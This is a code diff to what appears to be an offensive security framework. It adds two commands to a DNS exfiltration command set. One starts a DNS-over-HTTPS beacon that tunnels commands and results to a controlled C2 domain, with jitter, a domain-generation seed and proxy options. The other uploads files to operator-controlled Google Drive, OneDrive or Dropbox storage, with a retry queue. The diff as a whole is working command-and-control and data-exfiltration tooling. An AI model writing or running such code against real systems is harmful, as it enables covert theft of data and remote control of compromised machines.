@@ -94,6 +94,111 @@ class DNSExfilCommandSet(LazyOwnCommandSet):
             print_msg("Beacon stopped.")
 
     @cmd2.with_category(exfiltration_category)
+    def do_doh_beacon(self, line):
+        """Start a DNS-over-HTTPS (DoH) tunneling beacon.
+
+        Usage: doh_beacon --domain <c2.domain.com> [--resolver <doh_url>]
+               [--sleep <seconds>] [--jitter <percent>] [--dga-seed <secret>]
+               [--proxy <url>]
+
+        The DoH beacon tunnels heartbeats, commands and results as TXT
+        queries carried over HTTPS to a public DoH resolver. Requires a
+        cooperating authoritative DNS server for the controlled domain.
+        """
+        import shlex
+
+        args = shlex.split(line)
+        domain = self._extract(args, "--domain") or self.params.get("domain", "")
+        resolver = self._extract(args, "--resolver") or "https://cloudflare-dns.com/dns-query"
+        sleep_sec = int(self._extract(args, "--sleep") or "5")
+        jitter = int(self._extract(args, "--jitter") or "30")
+        dga_seed = self._extract(args, "--dga-seed") or ""
+        proxy = self._extract(args, "--proxy") or None
+
+        if not domain:
+            print_error("Usage: doh_beacon --domain <c2.domain.com> [--resolver <doh_url>]")
+            print_error("Set domain first: assign domain <domain>")
+            return
+
+        try:
+            from modules.doh_beacon import DoHBeacon
+        except ImportError as exc:
+            print_error(f"DoH beacon module not available: {exc}")
+            return
+
+        beacon = DoHBeacon(
+            domain=domain,
+            resolver_url=resolver,
+            sleep_seconds=sleep_sec,
+            jitter_percent=jitter,
+            proxy=proxy,
+            dga_seed=dga_seed,
+        )
+        print_msg(f"Starting DoH Beacon {beacon.beacon_id}")
+        print_msg(f"Domain: {beacon.current_domain}, Resolver: {resolver}, Sleep: {sleep_sec}s")
+        print_msg(f"Hostname: {beacon.hostname}")
+        try:
+            beacon.run()
+        except KeyboardInterrupt:
+            print_msg("Beacon stopped.")
+
+    @cmd2.with_category(exfiltration_category)
+    def do_cloud_exfil(self, line):
+        """Exfiltrate a file to operator-controlled cloud storage.
+
+        Usage: cloud_exfil <file_path> [--provider gdrive|onedrive|dropbox]
+               [--flush]
+
+        Uploads a file using the payload ``cloud_exfil`` tokens. Files that
+        fail (missing token, offline) queue in sessions/exfil_queue and retry
+        with --flush. Never raises; outcomes land in sessions/exfil_log.jsonl.
+        """
+        import shlex
+
+        args = shlex.split(line)
+        flush = "--flush" in args
+        provider = self._extract(args, "--provider")
+
+        try:
+            from core.config import load_payload
+            from modules.cloud_exfil import CloudExfilConfig, CloudExfilManager
+
+            config = CloudExfilConfig.from_payload(load_payload())
+        except Exception as exc:
+            print_error(f"cloud_exfil config unavailable: {exc}")
+            return
+
+        if provider:
+            config.provider = provider.strip().lower()
+        manager = CloudExfilManager(config)
+
+        if flush:
+            summary = manager.flush_queue()
+            print_msg(
+                f"Flush: {summary['retried']} retried, {summary['uploaded']} uploaded,"
+                f" {summary['kept']} kept in queue"
+            )
+            return
+
+        file_path = args[0] if args and not args[0].startswith("--") else ""
+        if not file_path:
+            print_error("Usage: cloud_exfil <file_path> [--provider gdrive|onedrive|dropbox] [--flush]")
+            return
+        if not os.path.exists(file_path):
+            print_error(f"File not found: {file_path}")
+            return
+
+        outcome = manager.upload(file_path)
+        status = outcome.get("status", "error")
+        detail = outcome.get("detail", "")
+        if status == "uploaded":
+            print_succ(f"Cloud exfil ({outcome.get('provider')}): uploaded — {detail}")
+        elif status == "queued":
+            print_warn(f"Cloud exfil ({outcome.get('provider')}): queued — {detail}")
+        else:
+            print_error(f"Cloud exfil ({outcome.get('provider')}): {detail}")
+
+    @cmd2.with_category(exfiltration_category)
     def do_dns_exfil_listen(self, line):
         """Start a DNS exfiltration listener on UDP port 53.
 
